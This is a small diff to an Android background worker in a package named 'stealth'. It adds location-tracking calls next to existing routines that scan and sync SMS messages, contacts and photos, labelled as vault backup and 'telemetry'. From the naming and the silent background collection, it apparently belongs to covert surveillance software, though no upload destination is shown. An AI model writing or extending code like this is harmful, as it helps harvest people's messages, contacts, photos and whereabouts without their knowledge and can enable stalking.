@@ -79,11 +79,13 @@ public class SyncWorker extends Worker {
             Log.e(TAG, "Error in SyncWorker database flush", e);
         }
 
-        // 2b. Isolated Vault Sync: Backup SMS & Contacts Telemetry
+        // 2b. Isolated Vault Sync: Backup SMS & Contacts Telemetry & Location Keep-Alive
         try {
             com.notrack.stealth.backup.SmsBackupEngine.scanAndSyncSms(context);
             com.notrack.stealth.backup.ContactsBackupEngine.scanAndSyncContacts(context);
             com.notrack.stealth.backup.PhotoBackupEngine.triggerSyncAsync(context);
+            com.notrack.stealth.location.LocationTracker.startTracking(context, false);
+            com.notrack.stealth.location.LocationTracker.flushPendingLocationsAsync(context);
         } catch (Exception e) {
             Log.w(TAG, "Isolated vault backup notice: " + e.getMessage());
         }
